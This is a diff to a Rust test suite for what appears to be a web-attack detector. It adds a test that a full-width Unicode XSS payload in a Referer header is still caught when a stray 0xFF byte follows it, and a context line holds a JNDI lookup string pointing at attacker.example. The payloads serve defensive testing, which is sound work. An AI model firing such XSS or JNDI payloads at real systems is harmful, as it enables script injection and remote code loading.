@@ -153,6 +153,30 @@ fn xss_referer_with_a_non_utf8_byte_is_still_inspected() {
     );
 }
 
+/// One stray byte must not switch off the detectors' Unicode folding for the
+/// rest of the value: the full-width `＜script＞` is caught as valid UTF-8, so
+/// it must still be caught with a trailing 0xFF.
+#[test]
+fn fullwidth_xss_referer_with_a_non_utf8_byte_is_still_inspected() {
+    let payload = "https://x.example/\u{ff1c}script\u{ff1e}alert(1)\u{ff1c}/script\u{ff1e}";
+    let plain = raw_headers(&[("user-agent", BROWSER_UA), ("referer", payload.as_bytes())]);
+    let control = detections(&plain);
+    assert!(!control.is_empty(), "control: the plain payload must be detected");
+
+    let headers = raw_headers(&[("user-agent", BROWSER_UA), ("referer", &with_ff(payload))]);
+    let referer = folded_value(&headers, "referer").expect("the Referer line was dropped from the fold");
+    assert_eq!(
+        referer,
+        format!("{payload}\u{ff}"),
+        "the valid UTF-8 run must be decoded as UTF-8"
+    );
+    let hits = detections(&headers);
+    assert!(
+        control.iter().all(|rule| hits.contains(rule)),
+        "a trailing 0xFF lost detections: {control:?} -> {hits:?}"
+    );
+}
+
 #[test]
 fn jndi_custom_header_with_a_non_utf8_byte_is_still_inspected() {
     let payload = "${jndi:ldap://attacker.example/a}";
